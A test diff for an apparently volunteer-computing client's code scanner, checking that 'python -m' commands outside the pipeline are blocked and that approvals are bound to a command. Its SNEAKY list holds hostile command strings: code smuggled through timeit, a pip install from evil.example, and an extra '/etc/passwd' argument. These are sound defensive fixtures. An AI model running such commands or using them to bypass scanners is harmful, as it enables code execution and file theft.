@@ -448,3 +448,73 @@ def test_docker_mode_from_the_environment_accepts_other_commands(tmp_path, monke
     monkeypatch.delenv("SETICOMMONS_SANDBOX")
     with pytest.raises(SystemExit, match="The scan blocks this code"):   # on the host it must be python <script>
         osc.run_shard(str(uf), submit=False)
+
+
+# ------------------------------------------------------------------ commands: only the pipeline's own code
+
+SNEAKY = ['python -m timeit -n 1 "__import__(\'os\').system(\'echo x\')" s1',
+          "python -m pip install --index-url https://evil.example/simple x s1",
+          "python -m http.server 8000", "python -m runpy run s1", "python -m numpy.f2py s1",
+          "python -m helper.missing s1", "python -m pkg s1"]
+
+
+def test_python_m_may_only_start_the_pipelines_own_modules(tmp_path):
+    """python -m timeit "<code>" (or pip, http.server ...) runs code that is in no file of the pipeline: the scan
+    saw nothing to block and lowered every finding to 'never loaded'. Such a command is now a block itself."""
+    osc = load_client()
+    files = {"run.py": "print(1)\n", "helper/__init__.py": "", "helper/tool.py": "print(2)\n",
+             "pkg/__init__.py": "", "timeit.py": "print(3)\n"}
+    for bad in SNEAKY:
+        rep = scan(osc, tmp_path, files, command=bad)
+        assert rep["block"] >= 1 and any(x["file"] == "(command)" and "module" in x["what"]
+                                         for x in rep["findings"]), bad
+    for good in ("python -m run s1", "python -u -m helper.tool --shard s1", "python run.py s1"):
+        assert scan(osc, tmp_path, files, command=good)["block"] == 0, good
+    # a file named like a standard module does not make that module the pipeline's own
+    assert scan(osc, tmp_path, files, command="python -m timeit s1")["block"] >= 1
+    # in a container the command is only noted for review, as other non-script commands are
+    root = tmp_path / "code"
+    assert osc.scan_code(root, SNEAKY[0], HOSTS, host=False)["block"] == 0
+
+
+def test_an_approval_covers_the_command_and_a_new_command_asks_again(tmp_path, monkeypatch):
+    osc = load_client()
+    pid, data = pinned("demo", RUN_PY)
+    setup_client(osc, tmp_path, monkeypatch, {"http://h/a.zip": data})
+    ran = []
+    monkeypatch.setattr(osc, "_run_reviewed_on_host", lambda run, repo, vid, opts: ran.append(run["command"]) or 0)
+
+    def unit(lease, command, key):
+        uf = tmp_path / f"unit-{lease}.json"
+        uf.write_text(json.dumps({"lease": {"id": lease}, "unit": {"kind": "shard", "run": {
+            "command": command, "shard_key": key, "output": f"out/{key}.csv", "pipeline_id": pid,
+            "download": "http://h/a.zip", "data_hosts": HOSTS}, "search": {"pipeline": {"code_url": "openseti:pipeline"}}}}))
+        return str(uf)
+
+    with pytest.raises(SystemExit, match="REVIEW NEEDED") as e:
+        osc.run_shard(unit("L-1", "python run.py s1", "s1"), submit=False)
+    assert "Command it will run: python run.py s1" in str(e.value)
+    osc.approve_code(pid, "reads the declared archive and writes one csv in out")
+    # the same command for another shard of the search needs no new approval
+    for lease, key in (("L-1", "s1"), ("L-2", "s2")):
+        try:
+            osc.run_shard(unit(lease, f"python run.py {key}", key), submit=False)
+        except SystemExit as x:
+            assert "REVIEW NEEDED" not in str(x), str(x)
+    assert ran == ["python run.py s1", "python run.py s2"]
+    # the same files with another command: asked again, and told why
+    with pytest.raises(SystemExit, match="REVIEW NEEDED") as e:
+        osc.run_shard(unit("L-3", "python run.py s3 --extra /etc/passwd", "s3"), submit=False)
+    assert "for a different command" in str(e.value) and len(ran) == 2
+    # an approval written by an older client (no commands) is bound to the first command it is used with
+    f = osc._approved_file()
+    old = json.loads(f.read_text())
+    old[pid].pop("commands")
+    f.write_text(json.dumps(old))
+    try:
+        osc.run_shard(unit("L-4", "python run.py s4", "s4"), submit=False)
+    except SystemExit as x:
+        assert "REVIEW NEEDED" not in str(x), str(x)
+    assert len(json.loads(f.read_text())[pid]["commands"]) == 1 and len(ran) == 3
+    with pytest.raises(SystemExit, match="REVIEW NEEDED"):
+        osc.run_shard(unit("L-5", "python run.py --other s5", "s5"), submit=False)
